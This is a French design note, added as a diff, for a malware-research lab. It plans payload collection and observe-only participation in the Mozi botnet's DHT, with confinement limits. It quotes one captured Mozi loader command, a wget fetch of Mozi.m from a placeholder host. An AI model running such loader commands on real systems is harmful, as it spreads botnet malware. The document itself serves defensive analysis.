@@ -1,0 +1,79 @@
+<!--
+  SPDX-License-Identifier: LicenseRef-CMSD-1.0
+  Copyright (c) 2026 CyberMind — Gérald Kerma <devel@cybermind.fr>
+  Source-Disclosed License — All rights reserved except as expressly granted.
+  See LICENCE-CMSD-1.0.md for terms.
+-->
+
+# Collecte systématique des charges + adhésion réelle à la DHT Mozi — conception
+
+Écrit pour : le propriétaire. Décisions prises (ci-dessous), construction après l'atterrissage de
+l'agent sas-banc en cours.
+
+## Constat (terrain gk6, 13/12)
+
+- Bandeau pensionnaire : « 0 charge(s) collectée(s) · 14 non collectée(s) · 2 ordres de
+  téléchargement relevés, non exécutés ». `relais-autorise.json` = `{"urls": []}`, relais Tor inactif.
+- Cause 1 : les chargeurs sont des GABARITS (`wget http://%s:%d/Mozi.m`, injection NewNTPServer) ;
+  l'hôte réel est rempli à l'exécution par le pair C2/DHT, absent de la commande captée →
+  `urls_de_session` n'extrait rien → liste vide → rien de collecté.
+- Cause 2 : la collecte n'a lieu que si le relais Tor est armé ; sur le pensionnaire il est éteint.
+- Cause 3 (le fond) : le clone armé parle à NOTRE répondeur DHT privé (bac fermé V4), donc aucun
+  VRAI ordre n'arrive. Le collecteur d'ordres DHT (v1) décode, mais rien à décoder.
+
+## Décisions
+
+1. **Collecte TOUJOURS, exécution séparée.** À l'armement d'un pensionnaire, les charges/scripts/
+   fichiers proposés sont COLLECTÉS systématiquement pour analyse et rapport. L'EXÉCUTION
+   (détonation/enchaînement dans un clone d'appareil) reste un geste distinct, sur demande.
+2. **Adhésion réelle à la DHT en UDP direct depuis gk6** (arbitrage du propriétaire 13/12) : Tor ne
+   transporte pas l'UDP ; le clone armé rejoint la vraie DHT Mozi en UDP direct depuis gk6 (le banc,
+   jamais gk2). Le botnet voit l'IP de gk6. OBSERVE + COLLECTE seulement.
+
+## Partie A — Collecte systématique des charges
+
+### Ce qui se construit (sas-banc)
+- **Résolution du gabarit** : quand un ordre de téléchargement a un hôte-gabarit (`%s`, `%d`,
+  placeholder), résoudre l'hôte:port depuis le CONTEXTE C2 — la destination que le clone a
+  réellement contactée pour ce dialogue, ou la source de l'ordre DHT capté (collecteur v1). Ajouter
+  l'URL résolue à `relais-autorise.json` (schéma, hôte, port, nom).
+- **Collecte automatique** : pour un pensionnaire armé, le relais passe en mode COLLECTE —
+  chaque chargeur autorisé est tiré par Tor (TCP), rangé dans le magasin de charges du passage
+  (`charges/<sha256>.zip`), SHA-256 calculé, puis analysé (famille, YARA, chaîne) et porté au
+  rapport. TOUJOURS, sans détoner.
+- **Frontière** : sortie des chargeurs TCP par Tor uniquement (jamais l'IP du banc pour les
+  chargeurs) ; gk6 uniquement ; stocké, jamais exécuté. Quota `ChargesMax`, bornes inchangées.
+  Une ligne d'audit par charge collectée.
+- **Exécution** : inchangée et distincte — le pont Vivarium→DeviceLab détone la session+charges
+  dans le modèle choisi, sur demande.
+
+## Partie B — Adhésion réelle à la DHT (UDP direct gk6)
+
+### Ce qui se construit (puits, Go)
+- **Sortie DHT UDP directe** quand le pensionnaire est armé en mode adhésion : les requêtes KRPC du
+  clone (ping/find_node/get_peers/announce_peer) sont relayées en UDP vers les nœuds d'amorçage et
+  pairs RÉELS (dht.transmissionbt.com, routeurs BT publics) ; les réponses reviennent au clone. Le
+  décodeur de config (collecteur v1) décode alors les VRAIS ordres, qui déclenchent la collecte
+  (Partie A).
+- **Frontière de confinement (non négociable)** :
+  - gk6 UNIQUEMENT (marqueur `/etc/secubox/devicelab/banc`), jamais gk2.
+  - OBSERVE + REÇOIT seulement : on ne RÉPUBLIE jamais la config vers d'autres pairs, on ne répond
+    pas aux requêtes d'autrui avec des données réelles (pas d'amplification, pas de nœud bot
+    fonctionnel), on n'exécute aucun ordre, on ne relaie aucune attaque.
+  - Démarre en OBSERVATION, activable par geste administrateur explicite, par passage.
+  - UDP sortant borné (débit, nombre de pairs, durée = vie du clone) ; une ligne d'audit à
+    l'adhésion et par ordre reçu ; adresses masquées à l'affichage.
+  - L'IP de gk6 est exposée à la DHT : assumé (banc), documenté.
+
+### Approche rejetée
+- Tunnel UDP anonymisant (WireGuard/VPN) : écarté par le propriétaire pour l'instant (UDP direct
+  gk6 retenu) ; réévaluable si l'exposition d'IP pose problème.
+
+## Ordre de construction
+1. Exposer `modele` dans `pensionnaire/vivant` (débloque le badge de la device map, devicelab 0.8.0).
+2. Partie A (collecte systématique).
+3. Partie B (adhésion DHT UDP directe), en observation, relecture sécurité avant activation.
+
+## Hors périmètre
+- Vérification ECDSA des ordres (v2 du collecteur, specs 2026-12-13-mozi-ordres-dht).
+- Validation d'un passage réel sur le modèle MIPS OpenWrt (rootfs posé sur gk6).
